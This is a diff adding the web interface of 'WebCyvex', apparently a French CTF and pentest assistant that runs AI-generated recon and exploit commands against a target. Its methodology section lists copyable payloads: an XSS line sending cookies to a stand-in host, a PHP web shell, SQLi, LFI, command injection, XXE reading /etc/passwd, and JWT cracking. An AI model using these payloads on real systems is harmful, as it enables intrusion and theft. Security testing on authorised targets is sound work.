@@ -1,0 +1,560 @@
+<!doctype html><html lang="fr"><head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>WebCyvex</title>
+<style>
+:root{
+  --bg:#0a0e0d; --bg2:#0e1615; --panel:#101e1c; --panel2:#0c1514;
+  --line:#1b2e2b; --line2:#24413d;
+  --txt:#dbeae7; --muted:#6f9a95;
+  --ac:#2dd4bf; --ac2:#14b8a6; --acdark:#0f6e63;
+  --danger:#ef6b4d; --warn:#eab308; --good:#34d399;
+  --mono:ui-monospace,"JetBrains Mono","Cascadia Code",Menlo,Consolas,monospace;
+}
+*{box-sizing:border-box}
+html,body{margin:0;background:
+  radial-gradient(1200px 600px at 80% -10%, #0f201d 0%, transparent 60%),
+  radial-gradient(900px 500px at -10% 110%, #0d1a18 0%, transparent 55%), var(--bg);
+  color:var(--txt);font-family:Inter,system-ui,"Segoe UI",sans-serif;font-size:14px}
+a{color:var(--ac)}
+::selection{background:var(--ac2);color:#041210}
+.wrap{max-width:1040px;margin:0 auto;padding:0 18px 60px}
+
+/* top bar */
+header{position:sticky;top:0;z-index:30;backdrop-filter:blur(10px);
+  background:linear-gradient(180deg, rgba(10,14,13,.92), rgba(10,14,13,.72));
+  border-bottom:1px solid var(--line)}
+.bar{max-width:1040px;margin:0 auto;padding:12px 18px;display:flex;align-items:center;gap:14px}
+.logo{font-weight:800;letter-spacing:.5px;font-size:18px;display:flex;align-items:center;gap:8px;white-space:nowrap}
+.logo b{color:var(--ac)}
+.logo .dot{width:9px;height:9px;border-radius:50%;background:var(--ac);box-shadow:0 0 10px var(--ac)}
+.target{flex:1;display:flex;gap:8px;align-items:center;background:var(--panel);
+  border:1px solid var(--line2);border-radius:10px;padding:2px 2px 2px 12px}
+.target input{flex:1;background:none;border:0;color:var(--txt);font-family:var(--mono);
+  font-size:13.5px;padding:10px 0;outline:none}
+.btn{cursor:pointer;border:0;border-radius:9px;padding:10px 16px;font-weight:600;font-size:13px;
+  background:var(--ac2);color:#04140f;transition:transform .08s ease,filter .15s ease}
+.btn:hover{filter:brightness(1.08)}.btn:active{transform:translateY(1px)}
+.btn.ghost{background:var(--panel2);color:var(--txt);border:1px solid var(--line2)}
+.btn.sm{padding:6px 11px;font-size:12px}
+.ollama{display:flex;align-items:center;gap:8px;font-size:12px;color:var(--muted);white-space:nowrap}
+.ollama .pill{display:flex;align-items:center;gap:6px;background:var(--panel);border:1px solid var(--line2);
+  border-radius:20px;padding:5px 10px}
+.ollama .led{width:8px;height:8px;border-radius:50%;background:var(--danger)}
+.ollama.on .led{background:var(--good);box-shadow:0 0 8px var(--good);animation:pulse 2s infinite}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:.5}}
+select{background:var(--panel);color:var(--txt);border:1px solid var(--line2);border-radius:8px;
+  padding:6px 8px;font-size:12px;font-family:var(--mono)}
+
+/* tabs */
+nav.tabs{display:flex;gap:4px;margin:18px 0 4px}
+nav.tabs button{background:none;border:0;color:var(--muted);padding:10px 16px;font-size:13.5px;
+  font-weight:600;cursor:pointer;border-bottom:2px solid transparent}
+nav.tabs button.on{color:var(--ac);border-bottom-color:var(--ac)}
+
+/* info chips */
+.chips{display:flex;flex-wrap:wrap;gap:8px;margin:12px 0}
+.chip{background:var(--panel);border:1px solid var(--line2);border-radius:20px;padding:6px 12px;font-size:12px}
+.chip b{color:var(--ac)}
+
+/* phase group */
+.phase{margin:16px 0 0;border:1px solid var(--line);border-radius:12px;overflow:hidden;background:var(--panel2)}
+.phase>summary{cursor:pointer;list-style:none;padding:12px 14px;display:flex;align-items:center;gap:10px;
+  font-weight:700;font-size:13px;user-select:none}
+.phase>summary::-webkit-details-marker{display:none}
+.phase>summary .caret{transition:transform .2s;color:var(--muted)}
+.phase[open]>summary .caret{transform:rotate(90deg)}
+.pbadge{font-size:10.5px;text-transform:uppercase;letter-spacing:.6px;padding:3px 8px;border-radius:6px;
+  background:var(--acdark);color:#d7fff7;font-weight:700}
+.pcount{margin-left:auto;color:var(--muted);font-size:12px;font-weight:500}
+
+/* command card */
+.card{border-top:1px solid var(--line);padding:14px;animation:fade .25s ease}
+@keyframes fade{from{opacity:0;transform:translateY(4px)}to{opacity:1;transform:none}}
+.card .meta{display:flex;align-items:center;gap:10px;margin-bottom:8px;flex-wrap:wrap}
+.prio{font-family:var(--mono);font-size:11px;color:#04140f;background:var(--ac);border-radius:6px;padding:2px 7px;font-weight:700}
+.tool{font-family:var(--mono);font-size:12px;color:var(--ac)}
+.desc{color:var(--muted);font-size:12.5px}
+.cmdrow{display:flex;gap:8px;align-items:stretch}
+.cmd{flex:1;font-family:var(--mono);font-size:13px;background:#071210;border:1px solid var(--line2);
+  border-radius:8px;padding:11px 12px;color:#c9f5ee;overflow-x:auto;white-space:pre}
+.actions{display:flex;flex-direction:column;gap:6px}
+.out{margin-top:10px;border-left:3px solid var(--ac2);background:#061110;border-radius:0 8px 8px 0;
+  padding:10px 12px;font-family:var(--mono);font-size:12px;white-space:pre-wrap;word-break:break-word;
+  max-height:340px;overflow:auto;color:#bfe9e2}
+.out .tag{display:inline-block;font-size:10px;letter-spacing:.5px;text-transform:uppercase;color:var(--ac2);margin-bottom:6px}
+.ai{margin-top:10px;border:1px dashed var(--ac2);border-radius:10px;background:
+  linear-gradient(180deg, rgba(45,212,191,.06), rgba(45,212,191,.02));padding:11px 13px;font-size:13px;line-height:1.55}
+.ai .tag{display:flex;align-items:center;gap:7px;font-size:11px;letter-spacing:.5px;text-transform:uppercase;
+  color:var(--ac);font-weight:700;margin-bottom:7px}
+.blocked{margin-top:10px;border-left:3px solid var(--danger);background:rgba(239,107,77,.08);
+  padding:9px 12px;border-radius:0 8px 8px 0;font-size:12.5px;color:#ffd3c7}
+.confirm{margin-top:10px;border-left:3px solid var(--warn);background:rgba(234,179,8,.08);
+  padding:10px 12px;border-radius:0 8px 8px 0;font-size:12.5px}
+
+/* vulns */
+.vuln{border:1px solid var(--line2);border-radius:10px;padding:12px 14px;margin:10px 0;background:var(--panel2)}
+.vuln .top{display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.lk{font-size:10.5px;text-transform:uppercase;letter-spacing:.5px;padding:2px 8px;border-radius:6px;font-weight:700}
+.lk.high{background:#3a1410;color:#ff8f72;border:1px solid #6b2316}
+.lk.medium{background:#352a07;color:#f1c84b;border:1px solid #6b5410}
+.lk.low{background:#0f2420;color:#6ee7d4;border:1px solid #1e4a42}
+.vtype{font-weight:700;color:var(--ac)}
+
+/* methodology */
+.method{border:1px solid var(--line);border-radius:12px;background:var(--panel2);padding:14px;margin:12px 0}
+.method h3{margin:0 0 4px;color:var(--ac);font-size:15px}
+.method .t{color:var(--muted);font-size:13px;margin-bottom:8px}
+
+.muted{color:var(--muted)}
+.loading{display:inline-block;width:14px;height:14px;border:2px solid var(--line2);border-top-color:var(--ac);
+  border-radius:50%;animation:spin .7s linear infinite;vertical-align:-2px}
+@keyframes spin{to{transform:rotate(360deg)}}
+.empty{color:var(--muted);text-align:center;padding:40px 0;font-size:13px}
+textarea{width:100%;min-height:120px;background:var(--panel);border:1px solid var(--line2);border-radius:10px;
+  color:var(--txt);font-family:var(--mono);font-size:13px;padding:12px;resize:vertical;outline:none}
+.scope{font-size:11.5px;color:var(--muted);border:1px solid var(--line);border-radius:8px;padding:8px 12px;margin-top:10px}
+.toast{position:fixed;bottom:22px;left:50%;transform:translateX(-50%) translateY(20px);opacity:0;
+  background:var(--ac2);color:#041210;font-weight:700;padding:10px 16px;border-radius:10px;transition:.25s;z-index:50;font-size:13px}
+.toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
+.msel{font-size:11px;color:var(--muted);display:flex;gap:5px;align-items:center}
+.chatlog{min-height:300px;max-height:60vh;overflow:auto;border:1px solid var(--line);border-radius:12px;background:var(--panel2);padding:14px;display:flex;flex-direction:column;gap:10px;margin:12px 0}
+.msg{max-width:86%;padding:10px 13px;border-radius:12px;font-size:13.5px;line-height:1.55;white-space:pre-wrap;word-break:break-word;animation:fade .2s ease}
+.msg.user{align-self:flex-end;background:var(--ac2);color:#04140f}
+.msg.ai{align-self:flex-start;background:#0c1a18;border:1px solid var(--line2)}
+.chatbar{display:flex;gap:8px;align-items:flex-end}
+.chatbar textarea{min-height:54px;min-width:0}
+.bar{flex-wrap:wrap}
+.target{min-width:260px}
+#planModel,#iaModel{max-width:210px}
+.actions-bar{display:flex;gap:8px;flex-wrap:wrap;align-items:center;margin:12px 0 2px}
+.cookie-wrap{display:flex;gap:6px;flex:1;min-width:280px}
+.cookie-wrap input{flex:1;min-width:0;background:var(--panel);border:1px solid var(--line2);border-radius:8px;color:var(--txt);font-family:var(--mono);font-size:12.5px;padding:9px;outline:none}
+.results-hint{font-size:12px;margin:3px 0 8px}.next-label{margin:10px 0 6px}.next-actions{margin:10px 0}.chat-intro{margin:10px 0 2px}
+.aitext{white-space:pre-wrap}.chrono{margin-bottom:10px}.accent-heading{color:var(--ac)}.vuln-payload{margin-top:8px}.qcopy{margin-left:auto}.sugg-space{margin-top:8px}.report-rows{margin-top:4px}
+.code-200{color:#34d399}.code-401,.code-403{color:#eab308}.code-other{color:#64d6c4}.report-changed{color:#34d399}.report-advice,.report-none{color:#7fb0a8}.report-unchanged{color:#5f8a84}
+.flag-chip{background:#0f2420;border-color:#1e4a42;margin:10px 0;font-size:14px;display:block}.sugg-space-block{margin:10px 0}.chatcopy{margin-top:6px}
+.outhead{display:flex;justify-content:space-between;align-items:center;margin-bottom:6px}
+</style></head>
+<body>
+<header><div class="bar">
+  <div class="logo"><span class="dot"></span>Web<b>Cyvex</b></div>
+  <div class="target">
+    <input id="target" placeholder="https://cible  ou  10.10.10.5:8080" autocomplete="off" spellcheck="false">
+    <button class="btn" id="go">Analyser</button>
+  </div>
+  <div class="ollama" id="ollamaBadge"><span class="pill"><span class="led"></span><span id="ollamaTxt">Ollama…</span></span>
+    <label class="msel">plan <select id="planModel" title="Modele pour les commandes/JSON"></select></label><label class="msel">IA <select id="iaModel" title="Modele pour l'analyse et le chat"></select></label></div>
+</div></header>
+
+<div class="wrap">
+  <nav class="tabs">
+    <button data-p="recon" class="on">Reconnaissance</button>
+    <button data-p="next">Étapes suivantes</button>
+    <button data-p="method">Méthodologie</button>
+    <button data-p="chat">Chat IA</button>
+  </nav>
+
+  <section id="recon">
+    <div class="actions-bar">
+      <button class="btn" id="quick">⚡ Scan rapide</button>
+      <button class="btn ghost" id="files">🔍 Fichiers sensibles</button>
+      <button class="btn ghost" id="comments">💬 Commentaires & inputs</button>
+      <button class="btn ghost" id="headers">🧪 Headers</button>
+      <div class="cookie-wrap">
+        <input id="cookieIn" placeholder="cookie à décoder (session=… / eyJ… / .eJw…)" spellcheck="false">
+        <button class="btn ghost" id="cookieBtn">🍪 Décoder</button>
+      </div>
+    </div>
+    <div class="muted results-hint">Résultats immédiats, <b>sans IA</b> — ils alimentent « Étapes suivantes ». Flags, cookies, commentaires et fichiers exposés détectés automatiquement.</div>
+    <div id="quickOut"></div>
+    <div id="reconInfo"></div>
+    <div id="reconOut"><div class="empty"><b>⚡ Scan rapide</b> pour les résultats immédiats, ou <b>Analyser</b> (IA) pour un plan sur mesure.</div></div>
+    <div class="scope">Périmètre : cibles autorisées uniquement (CTF, labs, scope bug bounty). Chaque commande s'exécute sur <b>ton clic</b>, sous liste blanche d'outils et contrôle de scope.</div>
+  </section>
+
+  <section id="next" hidden>
+    <p class="muted next-label">Colle ici ce que tu as collecté (en-têtes, techno, paramètres, cookies…) :</p>
+    <textarea id="findings" placeholder="Server: Apache/2.4.49&#10;PHP/7.4&#10;page item.php?id=1&#10;Set-Cookie: session=eyJ..."></textarea>
+    <div class="next-actions"><button class="btn" id="goNext">Analyser (phase exploit)</button></div>
+    <div id="vulnOut"></div>
+    <div id="nextOut"></div>
+  </section>
+
+  <section id="method" hidden></section>
+
+  <section id="chat" hidden>
+    <p class="muted chat-intro">Discussion directe avec le modèle <b>IA</b> (choisi en haut à droite). Cibles autorisées uniquement.</p>
+    <div class="chatlog" id="chatLog"></div>
+    <div class="chatbar"><textarea id="chatInput" placeholder="Ex : comment exploiter cette LFI ? lis cette sortie nmap…  (Entrée = envoyer, Shift+Entrée = nouvelle ligne)"></textarea><button class="btn" id="chatSend">Envoyer</button></div>
+  </section>
+</div>
+
+<div class="toast" id="toast">copié ✓</div>
+<script>
+const TOKEN="__WEBCYVEX_TOKEN__";
+const nativeFetch=window.fetch.bind(window);
+window.fetch=(url,opts={})=>{if(String(url).startsWith("/api/")){opts={...opts,headers:{...(opts.headers||{}),"X-Token":TOKEN}};}return nativeFetch(url,opts);};
+const $=s=>document.querySelector(s), $$=s=>[...document.querySelectorAll(s)];
+let PLAN_MODEL="", IA_MODEL="", HOST="";
+
+/* ---- toast + copy ---- */
+function toast(t){const e=$("#toast");e.textContent=t;e.classList.add("show");setTimeout(()=>e.classList.remove("show"),1100);}
+async function copy(text,btn){try{await navigator.clipboard.writeText(text);}catch(e){const ta=document.createElement("textarea");ta.value=text;document.body.appendChild(ta);ta.select();document.execCommand("copy");ta.remove();}
+  if(btn){const o=btn.textContent;btn.textContent="copié ✓";setTimeout(()=>btn.textContent=o,1100);}toast("copié ✓");}
+
+/* ---- tabs ---- */
+$$("nav.tabs button").forEach(b=>b.onclick=()=>{$$("nav.tabs button").forEach(x=>x.classList.remove("on"));b.classList.add("on");
+  ["recon","next","method","chat"].forEach(id=>$("#"+id).hidden=(id!==b.dataset.p));});
+
+/* ---- ollama ---- */
+async function warmup(m){if(!m)return;try{$("#ollamaTxt").textContent="chargement du modèle…";
+  await fetch("/api/warmup",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({model:m})});
+  $("#ollamaTxt").textContent="prêt ("+m.split("/").pop().slice(0,22)+")";}catch(e){$("#ollamaTxt").textContent="connecté";}}
+function fillSel(sel,models,prefer){sel.innerHTML="";
+  if(!models.length){const o=document.createElement("option");o.value="";o.textContent="(repli déterministe)";sel.appendChild(o);return "";}
+  models.forEach(m=>{const o=document.createElement("option");o.value=o.textContent=m;sel.appendChild(o);});
+  const pick=models.find(m=>prefer.some(k=>m.toLowerCase().includes(k)))||models[0];sel.value=pick;return pick;}
+async function loadModels(){
+  try{const r=await fetch("/api/models");const j=await r.json();
+    if(j.ok && j.models.length){
+      PLAN_MODEL=fillSel($("#planModel"),j.models,["coder","qwen"]);
+      IA_MODEL=fillSel($("#iaModel"),j.models,["whiterabbit","pentest","dolphin","neo"]);
+      $("#ollamaBadge").classList.add("on");$("#ollamaTxt").textContent="connecté";warmup(PLAN_MODEL);}
+    else{$("#ollamaTxt").textContent="aucun modèle";fillSel($("#planModel"),[],[]);fillSel($("#iaModel"),[],[]);}
+  }catch(e){$("#ollamaTxt").textContent="hors ligne";fillSel($("#planModel"),[],[]);fillSel($("#iaModel"),[],[]);}
+}
+$("#planModel").onchange=e=>{PLAN_MODEL=e.target.value;warmup(PLAN_MODEL);};
+$("#iaModel").onchange=e=>{IA_MODEL=e.target.value;warmup(IA_MODEL);};
+
+function showText(parent,cls,text){const e=document.createElement("div");e.className=cls;e.textContent=text||"";parent.replaceChildren(e);return e;}
+
+/* ---- command card ---- */
+function cardHTML(c){
+  const card=document.createElement("div");card.className="card";
+  const meta=document.createElement("div");meta.className="meta";
+  const prio=document.createElement("span");prio.className="prio";prio.textContent="P"+(Number.isFinite(+c.priority)?+c.priority:"?");
+  const tool=document.createElement("span");tool.className="tool";tool.textContent=c.tool||"";
+  const desc=document.createElement("span");desc.className="desc";desc.textContent=c.description||"";meta.append(prio,tool,desc);
+  const row=document.createElement("div");row.className="cmdrow";
+  const cmd=document.createElement("div");cmd.className="cmd";cmd.textContent=c.cmd||"";
+  const actions=document.createElement("div");actions.className="actions";
+  for(const [label,cls] of [["Copier","act-copy"],["Exécuter","act-exec"],["Détails IA","act-ai"]]){const b=document.createElement("button");b.className="btn sm "+(cls==="act-exec"?"":"ghost ")+cls;b.textContent=label;actions.appendChild(b);}
+  row.append(cmd,actions);const slot=document.createElement("div");slot.className="slot";card.append(meta,row,slot);return card;
+}
+function wireCard(el,c){
+  el.querySelector(".act-copy").onclick=ev=>copy(c.cmd,ev.target);
+  el.querySelector(".act-exec").onclick=()=>execCmd(c,el.querySelector(".slot"),false);
+  el.querySelector(".act-ai").onclick=()=>explain(c,el.querySelector(".slot"));
+}
+async function execCmd(c,slot,confirm){
+  slot.replaceChildren();const loading=document.createElement("div");loading.className="out";loading.textContent="sortie brute — exécution…";slot.appendChild(loading);
+  try{
+    const r=await fetch("/api/exec",{method:"POST",headers:{"Content-Type":"application/json"},
+      body:JSON.stringify({cmd:c.cmd,host:HOST,confirm_aggressive:confirm})});
+    const j=await r.json();
+    if(j.blocked){const e=document.createElement("div");e.className="blocked";e.textContent="⛔ Bloqué : "+(j.reason||"");slot.replaceChildren(e);return;}
+    if(j.needs_confirmation){const box=document.createElement("div");box.className="confirm";const reason=document.createElement("span");reason.textContent="⚠ "+(j.reason||"");const b=document.createElement("button");b.className="btn sm act-confirm";b.textContent="Confirmer l'exécution agressive";b.addEventListener("click",()=>execCmd(c,slot,true));box.append(reason,document.createElement("br"),b);slot.replaceChildren(box);return;}
+    const box=document.createElement("div");box.className="out";const label=document.createElement("div");label.className="tag";label.textContent="sortie brute · code "+j.code;
+    const text=document.createElement("div");text.className="otext";text.textContent=j.output||"(vide)";
+    const button=document.createElement("button");button.className="btn sm ghost outcopy";button.textContent="Copier";button.addEventListener("click",e=>copy(j.output||"",e.target));box.append(label,button,text);slot.replaceChildren(box);
+    c._output=j.output;
+  }catch(e){const box=document.createElement("div");box.className="blocked";box.textContent="erreur réseau : "+e;slot.replaceChildren(box);}
+}
+async function explain(c,slot){
+  const prev=slot.querySelector(".ai"); if(prev){prev.remove();return;}
+  const box=document.createElement("div");box.className="ai";
+  const label=document.createElement("div");label.className="tag";label.textContent="✦ Analyse IA";const wait=document.createElement("span");wait.className="loading";box.append(label,wait,document.createTextNode(" génération…"));
+  slot.appendChild(box);
+  const ctx=`la commande: ${c.cmd}\nphase: ${c.phase}\nbut: ${c.description}`+(c._output?`\nsortie obtenue:\n${(c._output||"").slice(0,1200)}`:"");
+  try{const r=await fetch("/api/explain",{method:"POST",headers:{"Content-Type":"application/json"},
+      body:JSON.stringify({prompt:"A quoi sert cette commande, comment lire sa sortie, et quoi faire ensuite ? "+ctx,model:IA_MODEL})});
+    const j=await r.json();const result=document.createElement("div");result.className="aitext";result.textContent=j.text||"(vide)";
+    const button=document.createElement("button");button.className="btn sm ghost aicopy";button.textContent="Copier l'analyse";button.addEventListener("click",e=>copy(j.text||"",e.target));box.replaceChildren(label,result,button);
+  }catch(_e){box.replaceChildren(label,document.createTextNode("indisponible."));}
+}
+
+/* ---- render plan ---- */
+const PHASES=["port_scan","tech_detect","content_discovery","sensitive_files","param_fuzz","subdomain","vuln_scan","exploit"];
+function renderPlan(plan,container){
+  container.replaceChildren();
+  if(plan.notes){const n=document.createElement("div");n.className="scope chrono";
+    n.textContent="📝 "+plan.notes;container.appendChild(n);}
+  const cmds=(plan.commands||[]).slice().sort((a,b)=>(a.priority||99)-(b.priority||99));
+  const byphase={};cmds.forEach(c=>{(byphase[c.phase=c.phase||"autre"]=byphase[c.phase]||[]).push(c);});
+  const order=[...PHASES.filter(p=>byphase[p]),...Object.keys(byphase).filter(p=>!PHASES.includes(p))];
+  if(!order.length){const e=document.createElement("div");e.className="empty";e.textContent="Aucune commande générée.";container.appendChild(e);return;}
+  order.forEach(ph=>{
+    const d=document.createElement("details");d.className="phase";d.open=true;
+    const summary=document.createElement("summary");const caret=document.createElement("span");caret.className="caret";caret.textContent="▸";
+    const badge=document.createElement("span");badge.className="pbadge";badge.textContent=ph;
+    const count=document.createElement("span");count.className="pcount";count.textContent=`${byphase[ph].length} commande(s)`;summary.append(caret,badge,count);d.appendChild(summary);
+    byphase[ph].forEach(c=>{const el=cardHTML(c);wireCard(el,c);d.appendChild(el);});
+    container.appendChild(d);
+  });
+}
+function renderInfo(plan,container){
+  container.replaceChildren();
+  const info=plan.info_to_collect||[];
+  if(info.length){const w=document.createElement("div");w.className="chips";
+    info.forEach(i=>{const c=document.createElement("span");c.className="chip";const b=document.createElement("b");b.textContent=i.item||"";c.append(b,document.createTextNode(" — "+(i.why||"")));w.appendChild(c);});
+    container.appendChild(w);}
+}
+function renderVulns(plan,container){
+  container.replaceChildren();const vs=plan.vulnerabilities||[];if(!vs.length)return;
+  const h=document.createElement("h3");h.className="accent-heading";h.textContent="Vulnérabilités probables";container.appendChild(h);
+  const levels=new Set(["low","medium","high","critical"]);
+  vs.forEach(v=>{const level=levels.has(v.likelihood)?v.likelihood:"low";
+    const el=document.createElement("div");el.className="vuln";
+    const top=document.createElement("div");top.className="top";
+    const badge=document.createElement("span");badge.classList.add("lk",level);badge.textContent=level;
+    const type=document.createElement("span");type.className="vtype";type.textContent=v.type||"";
+    const reason=document.createElement("span");reason.className="desc";reason.textContent=v.reason||"";
+    top.append(badge,type,reason);el.appendChild(top);
+    if(v.starter_payload){const row=document.createElement("div");row.className="cmdrow vuln-payload";
+      const payload=document.createElement("div");payload.className="cmd";payload.textContent=v.starter_payload;
+      const actions=document.createElement("div");actions.className="actions";
+      const button=document.createElement("button");button.className="btn sm ghost";button.textContent="Copier";
+      button.addEventListener("click",ev=>copy(v.starter_payload,ev.target));actions.appendChild(button);row.append(payload,actions);el.appendChild(row);}
+    container.appendChild(el);});
+}
+
+/* ---- analyze ---- */
+async function analyze(mode){
+  const url=$("#target").value.trim();
+  if(!url){toast("saisis une cible");return;}
+  const out=mode==="exploit"?$("#nextOut"):$("#reconOut");
+  out.replaceChildren();const progress=document.createElement("div");progress.className="empty";progress.textContent=`${PLAN_MODEL?"Ollama ("+PLAN_MODEL+")":"moteur déterministe"} génère le plan…`;out.appendChild(progress);
+  if(mode!=="exploit")$("#reconInfo").replaceChildren();
+  try{
+    const body={url,model:PLAN_MODEL,findings:mode==="exploit"?$("#findings").value:""};
+    const r=await fetch("/api/plan",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(body)});
+    const j=await r.json();HOST=j.target.host;
+    if(mode==="exploit"){renderVulns(j.plan,$("#vulnOut"));renderPlan(j.plan,out);}
+    else{renderInfo(j.plan,$("#reconInfo"));renderPlan(j.plan,out);}
+    const chrono=document.createElement("div");chrono.className="scope chrono";chrono.textContent=`⏱ généré en ${j.elapsed}s · ${j.source==="ollama"?"modèle "+j.model:"moteur déterministe (pas d'IA)"}`;out.prepend(chrono);
+    if(j.source==="fallback")toast("Ollama indispo → repli déterministe");
+  }catch(e){const box=document.createElement("div");box.className="blocked";box.textContent="erreur : "+e;out.replaceChildren(box);}
+}
+$("#go").onclick=()=>analyze("recon");
+$("#goNext").onclick=()=>analyze("exploit");
+$("#target").addEventListener("keydown",e=>{if(e.key==="Enter")analyze("recon");});
+
+/* ---- methodology ---- */
+const METHOD=[
+ ["SQLi","Injection SQL — le serveur colle ta saisie dans une requête.","' puis ' OR '1'='1' -- "],
+ ["XSS","Ton JS s'exécute chez une victime (bot admin) → vol de cookie.","<scr"+"ipt>fetch('//TOI/?c='+document.cookie)<\/scr"+"ipt>"],
+ ["LFI","Le serveur ouvre un fichier dont tu donnes le nom.","?page=php://filter/convert.base64-encode/resource=index"],
+ ["SSTI","Ta saisie est calculée par un moteur de template.","{{7*7}}"],
+ ["CmdInjection","Ta saisie part dans une commande système.","127.0.0.1;id"],
+ ["IDOR","Accéder aux données d'un autre via un id.","?id=123 -> 124"],
+ ["Upload","Déposer un fichier contenant du code.","shell.phtml : <?php system($_GET['c']);?>"],
+ ["SSRF","Forcer le serveur à requêter en interne.","?url=http://127.0.0.1/"],
+ ["XXE","XML qui lit un fichier du serveur.","<!ENTITY x SYSTEM \"file:///etc/passwd\">"],
+ ["Auth/JWT","Jeton modifiable si signature faible.","alg:none / hashcat -m 16500 token.jwt rockyou.txt"],
+ ["Deser","Désérialisation d'objets non fiables.","objets PHP/Java/pickle contrôlés"],
+ ["BusinessLogic","Abuser du workflow (prix, étapes, quantités).","quantité négative, étape sautée"],
+];
+(function(){const m=$("#method");METHOD.forEach(([t,d,p])=>{const el=document.createElement("div");el.className="method";
+  const h=document.createElement("h3");h.textContent=t;const desc=document.createElement("div");desc.className="t";desc.textContent=d;
+  const row=document.createElement("div");row.className="cmdrow";const payload=document.createElement("div");payload.className="cmd";payload.textContent=p;
+  const actions=document.createElement("div");actions.className="actions";const button=document.createElement("button");button.className="btn sm ghost mp";button.textContent="Copier";button.addEventListener("click",ev=>copy(p,ev.target));actions.appendChild(button);row.append(payload,actions);el.append(h,desc,row);m.appendChild(el);});})();
+
+/* ---- scan rapide deterministe (chemin sans IA) ---- */
+function hostOf(u){return u.replace(/^\w+:\/\//,"").split("/")[0].split(":")[0];}
+function baseOf(u){if(!/:\/\//.test(u))u="http://"+u;return u.replace(/\/+$/,"");}
+function quickCard(label,cmd){const el=document.createElement("div");el.className="card";
+  el.innerHTML=`<div class="meta"><span class="tool"></span><button class="btn sm ghost qcopy">Copier cmd</button></div><div class="cmd"></div><div class="slot"><div class="out"><span class="tag">en cours</span> <span class="loading"></span></div></div>`;
+  el.querySelector(".tool").textContent=label;el.querySelector(".cmd").textContent=cmd;
+  el.querySelector(".qcopy").onclick=e=>copy(cmd,e.target);return el;}
+async function decodeFlaskCookie(val,container){
+  val=val.replace(/^session=/,"").trim();
+  const card=document.createElement("div");card.className="card";
+  card.innerHTML=`<div class="meta"><span class="tool">🍪 cookie décodé (flask-unsign)</span></div><div class="slot"><div class="out"><span class="tag">décodage</span> <span class="loading"></span></div></div>`;
+  container.prepend(card);const slot=card.querySelector(".slot");
+  const cmd=`flask-unsign --decode --cookie '${val}'`;
+  try{const r=await fetch("/api/exec",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({cmd,host:HOST,confirm:true})});
+    const j=await r.json();const o=j.output||"";
+    if(j.blocked){showText(slot,"blocked","⛔ "+j.reason);return;}
+    if(/not found|command not found/i.test(o)){showText(slot,"confirm","flask-unsign non installé → pipx install flask-unsign");return;}
+    const danger=["otp","flag","admin","is_admin","role","password","secret","token","user_id"].filter(k=>new RegExp("['\"\\s]"+k+"['\"]?\\s*:","i").test(o));
+    slot.innerHTML=`<div class="out"><div class="tag"></div><button class="btn sm ghost outcopy">Copier</button><div class="otext"></div></div>`;
+    slot.querySelector(".tag").textContent="contenu (signé mais NON chiffré = lisible)";
+    if(danger.length){const sugg=document.createElement("div");sugg.className="sugg sugg-space";sugg.textContent="⚠ champs sensibles exposés côté client : "+danger.join(", ")+" — lis-les, ils ne devraient pas être là !";slot.appendChild(sugg);}
+    slot.querySelector(".otext").textContent=o||"(vide)";
+    slot.querySelector(".outcopy").onclick=e=>copy(o,e.target);
+  }catch(e){showText(slot,"blocked","erreur: "+e);}
+}
+/* ---- fichiers sensibles (inspiré de WebCocktail) ---- */
+async function sensitiveFiles(){
+  const raw=$("#target").value.trim();if(!raw){toast("saisis une cible");return;}
+  HOST=hostOf(raw);const B=baseOf(raw);
+  const paths=["robots.txt",".git/HEAD",".svn/entries",".DS_Store","server-status","server-info",
+    "config.php",".env","flag","flag.php","flag.txt","phpinfo.php","info.php","backup.zip","backup.rar",
+    "www.zip","web.zip","database.sql","db.sql","admin","admin.php","phpMyAdmin/","login","register",
+    "dashboard","index.php.bak","index.php~",".index.php.swp","sitemap.xml","api","uploads/"];
+  const urls=paths.map(p=>`-o /dev/null ${B}/${p}`).join(" ");
+  const cmd=`curl -s -w "%{http_code} %{url_effective}\\n" --max-time 25 ${urls}`;
+  const out=$("#quickOut");const card=document.createElement("div");card.className="card";
+  card.innerHTML=`<div class="meta"><span class="tool">🔍 fichiers sensibles</span></div><div class="slot"><div class="out"><span class="tag">scan (${paths.length} chemins)</span> <span class="loading"></span></div></div>`;
+  out.prepend(card);const slot=card.querySelector(".slot");
+  try{const r=await fetch("/api/exec",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({cmd,host:HOST,confirm:false})});
+    const j=await r.json();
+    if(j.blocked){showText(slot,"blocked","⛔ "+j.reason);return;}
+    const lines=(j.output||"").split("\n").filter(x=>x.trim());
+    const hits=lines.filter(l=>/^(200|301|302|401|403)\s/.test(l));
+    slot.innerHTML=`<div class="out"><div class="tag">intéressants (200/301/302/401/403) — 404 masqués</div><div class="otext"></div></div>`;
+    const text=slot.querySelector(".otext");
+    if(!hits.length)text.textContent="(que des 404 — rien d'exposé)";
+    hits.forEach(l=>{const parts=l.split(/\s+/),code=parts[0],url=parts[1]||"";const line=document.createElement("div");line.className=code==="200"?"code-200":(code==="403"||code==="401")?"code-401":"code-other";line.textContent=l;text.appendChild(line);const advice=fileAdvice(url);if(advice){const detail=document.createElement("div");detail.className="report-advice";detail.textContent="  → que faire : "+advice;text.appendChild(detail);}});
+  }catch(e){showText(slot,"blocked","erreur: "+e);}
+}
+/* ---- commentaires HTML + inputs cachés (souvent des indices/flags) ---- */
+function parseCommentsHidden(src){
+  const comments=[...src.matchAll(/<!--([\s\S]*?)-->/g)].map(m=>m[1].trim()).filter(x=>x);
+  const hidden=[...src.matchAll(/<input[^>]*type=["']?hidden["']?[^>]*>/gi)].map(m=>m[0]);
+  return {comments,hidden};
+}
+async function extractComments(){
+  const raw=$("#target").value.trim();if(!raw){toast("saisis une cible");return;}
+  HOST=hostOf(raw);const B=baseOf(raw);
+  const out=$("#quickOut");const card=document.createElement("div");card.className="card";
+  card.innerHTML=`<div class="meta"><span class="tool">💬 commentaires & inputs cachés</span></div><div class="slot"><div class="out"><span class="tag">analyse</span> <span class="loading"></span></div></div>`;
+  out.prepend(card);const slot=card.querySelector(".slot");
